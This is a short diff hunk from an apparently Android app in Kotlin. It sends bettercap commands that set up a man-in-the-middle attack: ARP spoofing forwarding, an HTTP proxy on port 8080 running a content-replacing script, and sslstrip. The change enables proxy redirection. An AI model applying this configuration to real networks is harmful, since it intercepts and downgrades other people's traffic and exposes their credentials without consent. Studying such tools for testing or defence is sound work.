@@ -1177,7 +1177,7 @@ class MainActivity : AppCompatActivity() {
             sendBettercapCommand("set arp.spoof.forwarding true")
             sendBettercapCommand("set http.proxy.address 0.0.0.0")
             sendBettercapCommand("set http.proxy.port 8080")
-            sendBettercapCommand("set http.proxy.redirect false")
+            sendBettercapCommand("set http.proxy.redirect true")
             sendBettercapCommand("set http.proxy.script /data/local/tmp/replace.js")
             sendBettercapCommand("set http.proxy.sslstrip true")
             sendBettercapCommand("http.proxy off")
